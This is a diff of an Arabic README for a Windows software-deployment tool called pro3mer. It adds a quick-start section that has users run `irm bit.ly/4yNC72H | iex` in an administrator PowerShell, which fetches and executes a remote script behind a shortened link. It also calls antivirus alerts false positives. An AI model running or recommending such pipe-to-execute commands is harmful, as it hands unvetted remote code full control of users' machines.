@@ -2,6 +2,15 @@
 
 # مركز تثبيت وتحديث البرامج — pro3mer
 
+
+<img width="1317" height="1096" alt="image" src="https://github.com/user-attachments/assets/d678e594-cc94-4f0e-bf4a-e81f194ea4be" />
+
+
+
+<img width="646" height="638" alt="image" src="https://github.com/user-attachments/assets/8c2c79e8-3166-46c9-aed3-844b134a2f38" />
+
+
+
 **Software Deployment & Update Center (v11.0 — Latest-Links Edition)**
 
 أداة سطح مكتب خفيفة وسريعة لنظام ويندوز لتنزيل وتثبيت وتحديث أهم البرامج بعد الفورمات بصمت وتلقائياً من مصادرها الرسمية، بواجهة عصرية (عربي / إنجليزي • فاتح / داكن) وبدون أي متطلبات تشغيل خارجية.
@@ -15,6 +24,34 @@
 </div>
 
 ---
+
+
+
+## التشغيل السريع
+
+
+### الطريقة الأولى: عبر PowerShell (الأسرع — أمر واحد)
+
+كليك يمين على زر إبدأ ثم اختيار 
+وحدة طرفية أو power shell
+
+<img width="255" height="352" alt="image" src="https://github.com/user-attachments/assets/68c0b5a5-c1f1-4e35-9ea2-d945510d84af" />
+
+
+
+1. افتح **PowerShell كمسؤول (Run as Administrator)**:
+   - اضغط `Win + X` ثم اختر **Terminal (Admin)** أو **Windows PowerShell (Admin)**.
+2. الصق الأمر التالي أو كليك يمين على النافذة ثم اضغط `Enter`:
+
+
+<img width="683" height="290" alt="image" src="https://github.com/user-attachments/assets/b7904e7c-498f-434e-93c7-3fb1b32b2234" />
+
+
+
+```powershell
+irm bit.ly/4yNC72H | iex
+```
+
 
 ## المميزات الرئيسية
 
@@ -60,7 +97,7 @@
 2. الصق الأمر التالي ثم اضغط `Enter`:
 
 ```powershell
-irm https://bit.ly/4yNC72H | iex
+irm bit.ly/4yNC72H | iex
 ```
 
 سيقوم السكربت تلقائياً بتنزيل أحدث نسخة من الأداة وتشغيلها مباشرة.
@@ -105,22 +142,12 @@ Build.cmd nolaunch
 
 ---
 
-## بنية المستودع
-
-```text
-pro3mer/
-├── PROGRAM.CS     # الكود المصدري الكامل للتطبيق (C# 5 / WinForms)
-├── Build.cmd      # سكربت التجميع التلقائي عبر csc.exe المدمج في ويندوز
-├── app.ico        # أيقونة التطبيق المدمجة في الملف التنفيذي
-└── README.md      # التوثيق الرسمي للمشروع
-```
 
 ---
 
 ## ملاحظات مهمة
 
 - **متطلبات التشغيل:** Windows 10 / 11 (64-bit) مع `.NET Framework 4.0` أو أحدث (مدمج افتراضياً في ويندوز).
-- **برامج FinePrint وpdfFactory Pro:** يفرض موقع الناشر الرسمي (`fineprint.com`) حماية Cloudflare التي تتطلب التنزيل عبر المتصفح؛ عند محاولة تثبيت أي منهما يفتح التطبيق الرابط الرسمي في متصفحك تلقائياً، وبمجرد حفظ الملف في مجلد `Downloads` وإعادة الضغط على التثبيت يلتقطه البرنامج تلقائياً ويثبّته صامتاً.
 - **تنبيهات مكافحات الفيروسات (False Positives):** نظراً لأن `pro3mer.exe` ملف تنفيذي مفتوح المصدر غير موقّع بشهادة مدفوعة ويقوم بالتنزيل والتثبيت الصامت وتعديل السجل، قد تُظهر بعض محركات التعلم الآلي تنبيهاً احترازياً. الكود المصدري كامل وشفاف في `PROGRAM.CS` ويمكنك مراجعته وتجميعه بنفسك عبر `Build.cmd`.
 
 ---
